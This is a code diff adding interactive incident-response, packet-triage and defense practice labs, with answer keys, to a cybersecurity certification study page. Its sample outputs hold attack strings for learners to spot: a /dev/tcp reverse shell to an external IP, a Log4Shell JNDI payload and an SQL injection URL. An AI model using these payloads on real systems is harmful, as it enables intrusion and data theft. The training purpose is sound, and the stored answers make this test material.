@@ -431,10 +431,12 @@
       <div class="sectionhead">
         <div class="sectiontitle">03 // INTERACTIVE EXAM PBQ SIMULATION LABS (HANDS ON PRACTICE)</div>
         <div class="filtergroup" id="pbqfiltergroup">
-          <button class="filterbtn active" data-filter="ALL">ALL LABS (6)</button>
+          <button class="filterbtn active" data-filter="ALL">ALL LABS (9)</button>
           <button class="filterbtn" data-filter="SEC+">SEC+ SY0 801</button>
           <button class="filterbtn" data-filter="CYSA+">CYSA+ CS0 004</button>
           <button class="filterbtn" data-filter="PENTEST+">PENTEST+ PT0 003</button>
+          <button class="filterbtn" data-filter="OPS">PRACTICAL OPS (3)</button>
+          <button class="filterbtn" id="startexammodebtn" style="border-color:var(--amber);color:var(--amber)">TIMED EXAM (5 PBQS // 15:00)</button>
         </div>
       </div>
       <div class="pbqgrid" id="pbqgrid"></div>
@@ -1396,6 +1398,321 @@ const PBQ_LABS = [
           { id: 'p2', cells: ['Step-by-step PoC exploit payloads, CVE IDs, and patch diffs'], options: ['Technical Findings Appendix', 'Executive Summary (C-Suite)'], answer: 'Technical Findings Appendix' }
         ],
         explanation: 'PT0-003 Domain 4.0: Executive summaries translate risk for leadership, while technical sections give engineers reproducible PoCs and fixes.' }
+    ]
+  },
+    {
+    id: 'lab_cli', code: 'LAB // 07', track: 'OPS', trackLabel: 'IR//SHELL CLI',
+    title: 'Live Incident Response CLI Terminal',
+    desc: '10 hands-on command-line terminal PBQs—type real Linux & Windows IR commands to hunt rogue PIDs, block C2 IPs, and lock down permissions.',
+    questions: [
+      {
+        type: 'cli', title: 'Terminate Malicious Reverse Shell Process',
+        prompt: 'A compromised Linux web server has an active reverse shell running under PID 8820. Type the exact command to forcefully terminate PID 8820.',
+        terminalOutput: 'root@web01:~# ps aux | grep sh\nwww-data  8820  0.2  0.1   4628  1820 ?        S    02:14   0:00 /bin/sh -i >& /dev/tcp/185.220.101.9/4444 0>&1\nroot      8845  0.0  0.0   6432   720 pts/0    S+   02:15   0:00 grep sh',
+        hint: 'Use kill with signal -9 followed by the PID number.',
+        expectedCmds: ['kill -9 8820', 'sudo kill -9 8820', 'kill -sigkill 8820'],
+        explanation: 'Linux Incident Response: kill -9 8820 sends SIGKILL to immediately terminate the rogue shell process.'
+      },
+      {
+        type: 'cli', title: 'Block Outbound C2 IP With iptables',
+        prompt: 'Block all outbound traffic to malicious C2 server 185.220.101.9 using iptables.',
+        terminalOutput: 'root@edgefw:~# netstat -antp | grep ESTABLISHED\ntcp        0      0 10.10.1.15:51422        185.220.101.9:443       ESTABLISHED 8820/sh',
+        hint: 'Format: iptables -A OUTPUT -d <IP> -j DROP',
+        expectedCmds: ['iptables -a output -d 185.220.101.9 -j drop', 'sudo iptables -a output -d 185.220.101.9 -j drop'],
+        explanation: 'Linux Firewalling: iptables -A OUTPUT -d 185.220.101.9 -j DROP appends a rule dropping all egress packets to the C2 IP.'
+      },
+      {
+        type: 'cli', title: 'Strip SUID Backdoor Permissions',
+        prompt: 'An attacker set the SUID bit (4755) on /tmp/.cache_sh. Strip SUID and world-execute permissions by setting mode 0600 on /tmp/.cache_sh.',
+        terminalOutput: 'root@web01:~# ls -la /tmp/.cache_sh\n-rwsr-xr-x 1 root root 1183448 Dec 27 02:11 /tmp/.cache_sh',
+        hint: 'Use chmod 0600 (or chmod 600) followed by the file path.',
+        expectedCmds: ['chmod 0600 /tmp/.cache_sh', 'chmod 600 /tmp/.cache_sh', 'chmod u-s /tmp/.cache_sh'],
+        explanation: 'Linux Hardening: chmod 0600 (or chmod u-s) removes the dangerous SUID root privilege escalation bit.'
+      },
+      {
+        type: 'cli', title: 'Hunt SSH Brute-Force Attempts in auth.log',
+        prompt: 'Filter /var/log/auth.log to display all lines containing "Failed password" so you can identify the attacking IP.',
+        terminalOutput: 'root@bastion:~# ls -lh /var/log/auth.log\n-rw-r----- 1 syslog adm 4.2M Dec 27 02:18 /var/log/auth.log',
+        hint: 'Use grep "Failed password" /var/log/auth.log',
+        expectedCmds: ['grep "failed password" /var/log/auth.log', "grep 'failed password' /var/log/auth.log", 'grep failed /var/log/auth.log'],
+        explanation: 'Log Triage: grep "Failed password" /var/log/auth.log isolates failed SSH authentication attempts for triage.'
+      },
+      {
+        type: 'cli', title: 'Deny Plaintext Telnet Port 23 via UFW',
+        prompt: 'A legacy management interface left plaintext Telnet (port 23) exposed. Block port 23 using ufw.',
+        terminalOutput: 'root@mgmt01:~# ufw status\nStatus: active\nTo                         Action      From\n--                         ------      ----\n22/tcp                     ALLOW       10.10.5.0/24\n23/tcp                     ALLOW       Anywhere',
+        hint: 'Type: ufw deny 23 (or ufw deny 23/tcp)',
+        expectedCmds: ['ufw deny 23', 'ufw deny 23/tcp', 'sudo ufw deny 23', 'sudo ufw deny 23/tcp'],
+        explanation: 'Network Hardening: ufw deny 23 blocks unencrypted Telnet traffic immediately.'
+      },
+      {
+        type: 'cli', title: 'Verify SHA-256 Integrity of Forensic Image',
+        prompt: 'Compute the SHA-256 cryptographic hash of evidence.dd to verify chain-of-custody integrity.',
+        terminalOutput: 'root@forensics:~# ls -l evidence.dd\n-rw-r--r-- 1 root root 536870912 Dec 27 02:22 evidence.dd',
+        hint: 'Use sha256sum followed by the filename.',
+        expectedCmds: ['sha256sum evidence.dd', 'shasum -a 256 evidence.dd'],
+        explanation: 'Digital Forensics: sha256sum generates a collision-resistant digest to prove forensic evidence was not altered.'
+      },
+      {
+        type: 'cli', title: 'Flush Poisoned Windows DNS Resolver Cache',
+        prompt: 'A Windows workstation was hit by local DNS cache poisoning redirecting intranet.corp to a rogue IP. Flush the local DNS cache.',
+        terminalOutput: 'C:\\Users\\Admin> nslookup intranet.corp\nName:    intranet.corp\nAddress: 91.214.124.88 (ROGUE IP)',
+        hint: 'Use ipconfig with the /flushdns switch.',
+        expectedCmds: ['ipconfig /flushdns'],
+        explanation: 'Windows Troubleshooting: ipconfig /flushdns clears poisoned DNS records from the client resolver cache.'
+      },
+      {
+        type: 'cli', title: 'Inspect Active Listening Network Sockets',
+        prompt: 'List all listening TCP and UDP sockets along with the owning process PID/program name using netstat.',
+        terminalOutput: 'root@app02:~# uptime\n 02:25:10 up 14 days,  3:11,  1 user,  load average: 1.42, 1.15, 0.98',
+        hint: 'Combine flags -t (TCP), -u (UDP), -l (listening), -n (numeric), and -p (program).',
+        expectedCmds: ['netstat -tulnp', 'netstat -tunlp', 'ss -tulnp', 'ss -tunlp'],
+        explanation: 'Live Triage: netstat -tulnp (or ss -tulnp) reveals hidden backdoor listeners and their associated PIDs.'
+      },
+      {
+        type: 'cli', title: 'Lock Compromised Linux User Account',
+        prompt: 'User account "jsmith" was compromised via credential stuffing. Immediately lock the account using usermod.',
+        terminalOutput: 'root@auth01:~# id jsmith\nuid=1004(jsmith) gid=1004(jsmith) groups=1004(jsmith),27(sudo)',
+        hint: 'Use usermod -L followed by the username.',
+        expectedCmds: ['usermod -l jsmith', 'sudo usermod -l jsmith', 'passwd -l jsmith', 'sudo passwd -l jsmith'],
+        explanation: 'Identity Containment: usermod -L (or passwd -l) locks the password hash to prevent further logins.'
+      },
+      {
+        type: 'cli', title: 'Generate 4096-Bit RSA SSH Key Pair',
+        prompt: 'Generate a new 4096-bit RSA SSH key pair using ssh-keygen to replace weak password logins.',
+        terminalOutput: 'admin@jump01:~$ ls -la ~/.ssh\ntotal 8\ndrwx------ 2 admin admin 4096 Dec 27 02:30 .',
+        hint: 'Format: ssh-keygen -t rsa -b 4096',
+        expectedCmds: ['ssh-keygen -t rsa -b 4096', 'ssh-keygen -b 4096 -t rsa'],
+        explanation: 'Access Hardening: ssh-keygen -t rsa -b 4096 creates a strong 4096-bit asymmetric key pair for passwordless SSH.'
+      }
+    ]
+  },
+  {
+    id: 'lab_pcap', code: 'LAB // 08', track: 'OPS', trackLabel: 'PCAP//VIEW',
+    title: 'Interactive Packet & Log Inspector',
+    desc: '10 clickable packet-capture and SIEM log triage PBQs—click the exact malicious packet or log entry in live traffic captures.',
+    questions: [
+      {
+        type: 'pcap', title: 'Identify Cleartext Credential Theft in PCAP Capture',
+        prompt: 'Inspect the captured Wireshark frames below and click the single packet leaking plaintext credentials over the network.',
+        packets: [
+          { id: 'p1', text: 'Frame 101 | 10.10.1.22 -> 10.10.1.1   | DNS   | Standard query 0x4a12 A portal.corp.local', malicious: false },
+          { id: 'p2', text: 'Frame 102 | 10.10.1.22 -> 10.10.2.50  | TLSv1.3| Application Data [Encrypted 1420 bytes]', malicious: false },
+          { id: 'p3', text: 'Frame 103 | 10.10.1.22 -> 10.10.2.80  | HTTP  | POST /login.php (user=admin&pass=Winter2026!)', malicious: true },
+          { id: 'p4', text: 'Frame 104 | 10.10.2.80 -> 10.10.1.22  | TCP   | 80 -> 52310 [ACK] Seq=1 Ack=412 Win=65535', malicious: false }
+        ],
+        explanation: 'Packet Triage: Frame 103 transmits credentials over unencrypted HTTP POST instead of HTTPS/TLS.'
+      },
+      {
+        type: 'pcap', title: 'Spot ARP Cache Poisoning (Man-in-the-Middle)',
+        prompt: 'Click the malicious ARP frame attempting to spoof the default gateway MAC address (10.10.1.1).',
+        packets: [
+          { id: 'p1', text: 'Frame 201 | aa:bb:cc:00:01:01 -> Broadcast | ARP | Who has 10.10.1.45? Tell 10.10.1.1', malicious: false },
+          { id: 'p2', text: 'Frame 202 | de:ad:be:ef:99:11 -> Broadcast | ARP | 10.10.1.1 is at de:ad:be:ef:99:11 (Duplicate IP)', malicious: true },
+          { id: 'p3', text: 'Frame 203 | aa:bb:cc:00:01:45 -> aa:bb:cc:00:01:01 | ARP | 10.10.1.45 is at aa:bb:cc:00:01:45', malicious: false },
+          { id: 'p4', text: 'Frame 204 | 10.10.1.45 -> 8.8.8.8 | DNS | Standard query A ubuntu.com', malicious: false }
+        ],
+        explanation: 'Layer 2 Defense: Frame 202 sends a gratuitous ARP reply claiming gateway IP 10.10.1.1 belongs to rogue MAC de:ad:be:ef:99:11.'
+      },
+      {
+        type: 'pcap', title: 'Detect DNS Tunneling Exfiltration in Packet Capture',
+        prompt: 'Click the DNS packet exhibiting high-entropy hex/base64 data exfiltration.',
+        packets: [
+          { id: 'p1', text: 'Frame 301 | 10.10.4.18 -> 10.10.1.10 | DNS | Standard query A microsoft.com', malicious: false },
+          { id: 'p2', text: 'Frame 302 | 10.10.4.18 -> 10.10.1.10 | DNS | Standard query TXT 89f4a2c9e1b04d77a8c1f9e2b3d4.exfil.xyz', malicious: true },
+          { id: 'p3', text: 'Frame 303 | 10.10.1.10 -> 10.10.4.18 | DNS | Standard query response A 20.112.250.133', malicious: false },
+          { id: 'p4', text: 'Frame 304 | 10.10.4.18 -> 10.10.1.10 | DNS | Standard query AAAA windows.com', malicious: false }
+        ],
+        explanation: 'Covert Channels: Frame 302 encodes stolen data inside a long TXT subdomain query.'
+      },
+      {
+        type: 'pcap', title: 'Pinpoint SQL Injection Payload in Web Access Logs',
+        prompt: 'Click the web server log line containing an active SQL injection authentication bypass attempt.',
+        packets: [
+          { id: 'p1', text: '10.10.8.14 - - [27/Dec/2026:03:01:10] "GET /assets/app.css HTTP/1.1" 200 18420', malicious: false },
+          { id: 'p2', text: '10.10.8.14 - - [27/Dec/2026:03:01:12] "POST /api/auth HTTP/1.1" 401 312', malicious: false },
+          { id: 'p3', text: '185.100.87.202 - - [27/Dec/2026:03:01:15] "GET /profile?id=1%27%20OR%20%271%27=%271 HTTP/1.1" 200 94810', malicious: true },
+          { id: 'p4', text: '10.10.8.14 - - [27/Dec/2026:03:01:18] "GET /favicon.ico HTTP/1.1" 200 1150', malicious: false }
+        ],
+        explanation: 'Web Log Hunting: Line 3 injects URL-encoded \' OR \'1\'=\'1 into the id parameter and returns HTTP 200 with 94KB of data.'
+      },
+      {
+        type: 'pcap', title: 'Identify Nmap SYN Stealth Port Scan in Firewall Logs',
+        prompt: 'Click the packet showing an incoming TCP SYN port-scan probe against port 445.',
+        packets: [
+          { id: 'p1', text: 'Frame 501 | 10.10.1.5 -> 10.10.2.10 | TCP | 443 -> 54112 [SYN, ACK] Seq=0 Ack=1', malicious: false },
+          { id: 'p2', text: 'Frame 502 | 45.33.22.11 -> 10.10.2.10 | TCP | 49152 -> 445 [SYN] Win=1024 Len=0 (Probe 1/500)', malicious: true },
+          { id: 'p3', text: 'Frame 503 | 10.10.2.10 -> 10.10.1.5 | TCP | 54112 -> 443 [ACK] Seq=1 Ack=1', malicious: false },
+          { id: 'p4', text: 'Frame 504 | 10.10.1.5 -> 10.10.2.10 | TLSv1.3 | Server Hello, Change Cipher Spec', malicious: false }
+        ],
+        explanation: 'Recon Detection: Frame 502 shows an external IP sending raw TCP SYN probes with Win=1024 to enumerate SMB port 445.'
+      },
+      {
+        type: 'pcap', title: 'Detect Log4Shell JNDI Exploit String in HTTP Headers',
+        prompt: 'Click the HTTP request attempting a Log4j JNDI LDAP remote code execution callback.',
+        packets: [
+          { id: 'p1', text: 'GET /health HTTP/1.1 | User-Agent: ELB-HealthChecker/2.0 | Status: 200', malicious: false },
+          { id: 'p2', text: 'GET /api/search?q=laptop HTTP/1.1 | User-Agent: Mozilla/5.0 | Status: 200', malicious: false },
+          { id: 'p3', text: 'GET / HTTP/1.1 | User-Agent: ${jndi:ldap://103.21.244.8:1389/Exploit} | Status: 400', malicious: true },
+          { id: 'p4', text: 'POST /api/cart HTTP/1.1 | User-Agent: Chrome/131.0 | Status: 201', malicious: false }
+        ],
+        explanation: 'Exploit Triage: The ${jndi:ldap://...} lookup string in User-Agent is a classic CVE-2021-44228 Log4Shell exploit attempt.'
+      },
+      {
+        type: 'pcap', title: 'Spot Kerberoasting TGS Request in Windows Logs',
+        prompt: 'Click the Windows Event Log line showing a suspicious RC4-encrypted TGS service ticket request.',
+        packets: [
+          { id: 'p1', text: 'Event 4624 | Logon Type 3 | Account: WORKSTATION04$ | Auth: Kerberos AES256', malicious: false },
+          { id: 'p2', text: 'Event 4769 | Service: MSSQLSvc/DBPROD:1433 | Ticket Encryption: 0x17 (RC4-HMAC) | Client: 10.10.5.44', malicious: true },
+          { id: 'p3', text: 'Event 4634 | Account Logoff | Account: svc_backup | Logon ID: 0x3e7', malicious: false },
+          { id: 'p4', text: 'Event 4768 | TGT Request | Account: mlin | Ticket Encryption: 0x12 (AES256-CTS)', malicious: false }
+        ],
+        explanation: 'Active Directory Hunting: Event 4769 requesting RC4-HMAC (0x17) encryption for a SQL SPN from a workstation signals Kerberoasting.'
+      },
+      {
+        type: 'pcap', title: 'Identify SMB Lateral Movement / PsExec Execution',
+        prompt: 'Click the SMB packet creating a remote service executable on an internal domain host.',
+        packets: [
+          { id: 'p1', text: 'Frame 801 | 10.10.3.12 -> 10.10.3.20 | SMB2 | Tree Connect Request \\\\FILESRV\\Public', malicious: false },
+          { id: 'p2', text: 'Frame 802 | 10.10.3.12 -> 10.10.3.20 | SMB2 | Read Request File: Q4_Report.xlsx', malicious: false },
+          { id: 'p3', text: 'Frame 803 | 10.10.3.99 -> 10.10.1.5  | SMB2 | Create Request File: \\\\ADDC01\\ADMIN$\\PSEXESVC.exe', malicious: true },
+          { id: 'p4', text: 'Frame 804 | 10.10.3.20 -> 10.10.3.12 | SMB2 | Close Response Status: STATUS_SUCCESS', malicious: false }
+        ],
+        explanation: 'Lateral Movement: Writing PSEXESVC.exe to the hidden ADMIN$ share on ADDC01 indicates active remote execution.'
+      },
+      {
+        type: 'pcap', title: 'Detect Cloud SSRF Metadata Credential Theft',
+        prompt: 'Click the web proxy log line showing an attacker exploiting SSRF to query cloud instance metadata.',
+        packets: [
+          { id: 'p1', text: 'PROXY | GET https://stripe.com | Status: 200 | Host: web01', malicious: false },
+          { id: 'p2', text: 'PROXY | GET http://169.254.169 | Status: 200 | Host: web01', malicious: true },
+          { id: 'p3', text: 'PROXY | POST https://slack.com | Status: 200 | Host: alert01', malicious: false },
+          { id: 'p4', text: 'PROXY | GET https://amazonaws.com | Status: 200 | Host: web01', malicious: false }
+        ],
+        explanation: 'Cloud Security: Querying link-local IP 169.254.169.254 retrieves temporary EC2 IAM role credentials via SSRF.'
+      },
+      {
+        type: 'pcap', title: 'Spot Oversized ICMP Ping Tunnel Exfiltration',
+        prompt: 'Click the anomalous ICMP packet carrying suspiciously large non-standard payload data.',
+        packets: [
+          { id: 'p1', text: 'Frame 901 | 10.10.1.1 -> 10.10.1.50 | ICMP | Echo (ping) request id=0x0001, seq=1 (32 bytes)', malicious: false },
+          { id: 'p2', text: 'Frame 902 | 10.10.1.50 -> 10.10.1.1 | ICMP | Echo (ping) reply id=0x0001, seq=1 (32 bytes)', malicious: false },
+          { id: 'p3', text: 'Frame 903 | 10.10.1.50 -> 185.220.101.9 | ICMP | Echo request id=0x9912 (1472 bytes encrypted payload)', malicious: true },
+          { id: 'p4', text: 'Frame 904 | 10.10.1.1 -> 10.10.1.51 | ICMP | Echo (ping) request id=0x0001, seq=2 (32 bytes)', malicious: false }
+        ],
+        explanation: 'Traffic Analysis: Standard pings carry 32–56 bytes; a 1472-byte ICMP packet to an external IP indicates ICMP tunneling.'
+      }
+    ]
+  },
+   {
+    id: 'lab_ops', code: 'LAB // 09', track: 'OPS', trackLabel: 'PRACTICAL OPS',
+    title: 'Cloud, Phishing & Breach Defense Lab',
+    desc: '10 real-world operational PBQs for anyone—spot phishing lures, lock down AWS S3 & IAM, survive ransomware, and harden personal/enterprise accounts.',
+    questions: [
+      {
+        type: 'table', title: 'Real-World Phishing & Social Engineering Triage',
+        prompt: 'Inspect each incoming message and decide the safest user/SOC action.',
+        columns: ['Message Indicator', 'Context', 'Action'],
+        rows: [
+          { id: 'o1', cells: ['Urgent wire transfer PDF from "CEO" via Gmail'], options: ['Verify Out-of-Band by Phone', 'Reply Asking for Routing #'], answer: 'Verify Out-of-Band by Phone' },
+          { id: 'o2', cells: ['Unexpected MFA push notification at 2:00 AM'], options: ['Deny Push & Reset Password', 'Approve to Stop Popups'], answer: 'Deny Push & Reset Password' },
+          { id: 'o3', cells: ['USB drive found in office parking lot'], options: ['Turn In to Security Team', 'Plug Into Work PC to Find Owner'], answer: 'Turn In to Security Team' }
+        ],
+        explanation: 'Practical Defense: Out-of-band voice verification stops BEC wire fraud, denying unexpected MFA prompts stops MFA fatigue, and unknown USBs must never be plugged in.'
+      },
+      {
+        type: 'table', title: 'AWS Cloud Storage & IAM Lockdown',
+        prompt: 'Fix each common cloud security misconfiguration before data leaks.',
+        columns: ['Cloud Finding', 'Secure Fix'],
+        rows: [
+          { id: 'c1', cells: ['S3 customer backup bucket set to Public Read'], options: ['Enable Block Public Access + Bucket Policy', 'Rename Bucket to Random String'], answer: 'Enable Block Public Access + Bucket Policy' },
+          { id: 'c2', cells: ['Root AWS account used for daily CLI tasks'], options: ['Lock Root With Hardware MFA + Use IAM Roles', 'Share Root Keys in Private Slack'], answer: 'Lock Root With Hardware MFA + Use IAM Roles' },
+          { id: 'c3', cells: ['API access key committed to GitHub repository'], options: ['Revoke Key Immediately + Rotate Secrets', 'Delete Commit Message Only'], answer: 'Revoke Key Immediately + Rotate Secrets' }
+        ],
+        explanation: 'Cloud Operations: Public S3 buckets are indexed within minutes, root accounts must stay locked with MFA, and leaked Git keys must be revoked immediately.'
+      },
+      {
+        type: 'table', title: 'Ransomware Outbreak First-10-Minutes Playbook',
+        prompt: 'Choose the right containment step during an active ransomware encryption event.',
+        columns: ['Situation', 'Immediate Response'],
+        rows: [
+          { id: 'r1', cells: ['Workstation actively encrypting shared network drives'], options: ['Isolate Network / Unplug Ethernet Immediately', 'Pay Ransomware Bitcoin Wallet'], answer: 'Isolate Network / Unplug Ethernet Immediately' },
+          { id: 'r2', cells: ['Preparing backups to survive ransomware'], options: ['3-2-1 Rule With Immutable Offline Copy', 'Sync All Backups to Live SMB Share'], answer: '3-2-1 Rule With Immutable Offline Copy' }
+        ],
+        explanation: 'Breach Survival: Network isolation halts lateral SMB encryption, while immutable offline backups guarantee recovery without paying ransoms.'
+      },
+      {
+        type: 'table', title: 'Home & Enterprise Router / Wi-Fi Hardening',
+        prompt: 'Configure wireless and gateway settings to block local attackers.',
+        columns: ['Router Setting', 'Secure Configuration'],
+        rows: [
+          { id: 'w1', cells: ['Wireless Encryption Protocol'], options: ['WPA3-Personal / WPA2-AES', 'WEP / WPA-TKIP'], answer: 'WPA3-Personal / WPA2-AES' },
+          { id: 'w2', cells: ['Wi-Fi Protected Setup (WPS) PIN'], options: ['Disable WPS Completely', 'Leave Enabled for Guests'], answer: 'Disable WPS Completely' },
+          { id: 'w3', cells: ['Remote Admin Web Interface'], options: ['Disable WAN Admin + Change Default Password', 'Expose HTTP Port 80 to Internet'], answer: 'Disable WAN Admin + Change Default Password' }
+        ],
+        explanation: 'Network Hygiene: Disabling WPS stops brute-force PIN attacks, and disabling WAN admin prevents external router takeover.'
+      },
+      {
+        type: 'table', title: 'Password & Multi-Factor Authentication Hygiene',
+        prompt: 'Select the most resilient authentication control for each account tier.',
+        columns: ['Account Type', 'Recommended Protection'],
+        rows: [
+          { id: 'p1', cells: ['Admin / Cloud / Banking Accounts'], options: ['Hardware Security Key (FIDO2) + Password Manager', 'SMS Text Message Codes'], answer: 'Hardware Security Key (FIDO2) + Password Manager' },
+          { id: 'p2', cells: ['Password Creation Strategy'], options: ['Unique 16+ Char Random Passwords per Site', 'Same Strong Password With Year at End'], answer: 'Unique 16+ Char Random Passwords per Site' }
+        ],
+        explanation: 'Account Defense: Unique passwords prevent credential stuffing from third-party breaches, and FIDO2 keys defeat phishing and SIM swaps.'
+      },
+      {
+        type: 'table', title: 'Web Application Input & API Security',
+        prompt: 'Match each web security control to the threat it prevents.',
+        columns: ['Control', 'Threat Mitigated'],
+        rows: [
+          { id: 'a1', cells: ['Parameterized SQL Prepared Statements'], options: ['SQL Injection Database Dump', 'DDoS Volumetric Flood'], answer: 'SQL Injection Database Dump' },
+          { id: 'a2', cells: ['Rate Limiting + Account Lockout Throttling'], options: ['Automated Credential Stuffing', 'ARP Cache Poisoning'], answer: 'Automated Credential Stuffing' },
+          { id: 'a3', cells: ['Strict Content-Security-Policy (CSP) Header'], options: ['Cross-Site Scripting (XSS) Script Injection', 'Rogue DHCP Spoofing'], answer: 'Cross-Site Scripting (XSS) Script Injection' }
+        ],
+        explanation: 'AppSec Basics: Prepared statements stop SQLi, rate limiting slows credential stuffing, and CSP blocks unauthorized inline scripts.'
+      },
+      {
+        type: 'table', title: 'Endpoint & OS Hardening Essentials',
+        prompt: 'Select the proper system hardening action for each endpoint risk.',
+        columns: ['Endpoint Risk', 'Hardening Control'],
+        rows: [
+          { id: 'e1', cells: ['Stolen Laptop With Sensitive Client Files'], options: ['Full-Disk Encryption (BitLocker / FileVault)', 'Hide Files in Hidden Folder'], answer: 'Full-Disk Encryption (BitLocker / FileVault)' },
+          { id: 'e2', cells: ['Users Running Daily Web Browsing as Local Admin'], options: ['Enforce Principle of Least Privilege Standard User', 'Disable OS Automatic Updates'], answer: 'Enforce Principle of Least Privilege Standard User' }
+        ],
+        explanation: 'Endpoint Defense: Full-disk encryption protects stolen hardware offline, and standard user accounts prevent drive-by malware from installing system-wide.'
+      },
+      {
+        type: 'table', title: 'Public Wi-Fi & Travel Security Protocol',
+        prompt: 'Choose the safest practice when working remotely from airports or cafes.',
+        columns: ['Travel Scenario', 'Safe Practice'],
+        rows: [
+          { id: 't1', cells: ['Connecting to Untrusted Airport Hotspot'], options: ['Use Encrypted WireGuard/IPsec VPN + HTTPS Only', 'Disable Firewall for Faster Speed'], answer: 'Use Encrypted WireGuard/IPsec VPN + HTTPS Only' },
+          { id: 't2', cells: ['Charging Phone at Public USB Kiosk'], options: ['Use Own AC Wall Adapter or USB Data Blocker', 'Plug Directly Into Public USB Port'], answer: 'Use Own AC Wall Adapter or USB Data Blocker' }
+        ],
+        explanation: 'Travel Security: VPNs encrypt traffic on untrusted networks, and AC adapters/data blockers prevent juice-jacking data pins.'
+      },
+      {
+        type: 'table', title: 'Third-Party Vendor & Supply Chain Risk',
+        prompt: 'Assign the proper security control before onboarding a new SaaS vendor.',
+        columns: ['Vendor Onboarding Step', 'Required Security Verification'],
+        rows: [
+          { id: 'v1', cells: ['Verify Vendor Internal Security Controls'], options: ['Review Independent SOC 2 Type II Report', 'Trust Vendor Marketing Brochure'], answer: 'Review Independent SOC 2 Type II Report' },
+          { id: 'v2', cells: ['Grant Vendor API Access to Customer Data'], options: ['Scope Read-Only Least-Privilege OAuth Tokens', 'Provide Full Database Admin Password'], answer: 'Scope Read-Only Least-Privilege OAuth Tokens' }
+        ],
+        explanation: 'Vendor Risk: SOC 2 Type II audits verify operational controls over time, and least-privilege API scopes limit third-party breach impact.'
+      },
+      {
+        type: 'table', title: 'Incident Escalation & Breach Notification',
+        prompt: 'Select the right action when sensitive customer PII is confirmed exposed.',
+        columns: ['Incident Milestone', 'Required Action'],
+        rows: [
+          { id: 'i1', cells: ['Legal & Regulatory Breach Disclosure'], options: ['Engage Legal Counsel & Notify Regulators/Users on Time', 'Hide Breach From Customers Indefinitely'], answer: 'Engage Legal Counsel & Notify Regulators/Users on Time' },
+          { id: 'i2', cells: ['Post-Incident Team Review'], options: ['Run Blameless Lessons Learned & Update Playbooks', 'Delete All Incident Logs'], answer: 'Run Blameless Lessons Learned & Update Playbooks' }
+        ],
+        explanation: 'Incident Governance: Timely legal notification fulfills compliance laws, and blameless reviews strengthen defenses against repeat incidents.'
+      }
     ]
   }
 ];
